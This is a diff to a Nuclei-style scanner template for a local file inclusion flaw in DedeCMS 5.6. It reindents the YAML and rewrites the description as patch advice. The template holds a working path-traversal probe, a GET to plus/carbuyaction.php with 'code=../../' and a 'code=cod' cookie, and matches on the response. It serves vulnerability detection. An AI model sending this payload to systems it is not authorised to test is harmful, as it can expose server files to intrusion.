@@ -4,9 +4,9 @@ info:
   name: DedeCmsV5.6 Carbuyaction Fileinclude
   author: pikpikcu
   severity: high
-  description: A vulnerability in DedeCMS's 'carbuyaction.php' endpoint allows remote attackers to return the content of locally stored files via a vulnerability in the 'code' parameter.
+  description: A flaw in DedeCMS could allow unauthorized access to sensitive server files. This risk could lead to data breaches. The IT team should update DedeCMS to a patched version to resolve this vulnerability.
   reference:
-    - https://www.cnblogs.com/milantgh/p/3615986.html
+  - https://www.cnblogs.com/milantgh/p/3615986.html
   classification:
     cpe: cpe:2.3:a:dedecms:dedecms:*:*:*:*:*:*:*:*
   metadata:
@@ -18,23 +18,23 @@ info:
   tags: dedecms,vuln
 
 http:
-  - method: GET
-    path:
-      - '{{BaseURL}}/plus/carbuyaction.php?dopost=return&code=../../'
+- method: GET
+  path:
+  - '{{BaseURL}}/plus/carbuyaction.php?dopost=return&code=../../'
 
-    headers:
-      Cookie: code=cod
-    host-redirects: true
+  headers:
+    Cookie: code=cod
+  host-redirects: true
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        words:
-          - "Cod::respond()"
-        part: body
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - "Cod::respond()"
+    part: body
+    condition: and
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502204a53247687b6d2d2fc12484105301500f52cb01667a9671e9d17b51e6660f46d022100f849b7613c85fec6ad342af83a689b87caa372ae9edea586667126c949b5cbec:922c64590222798bb761d5b6d8e72950
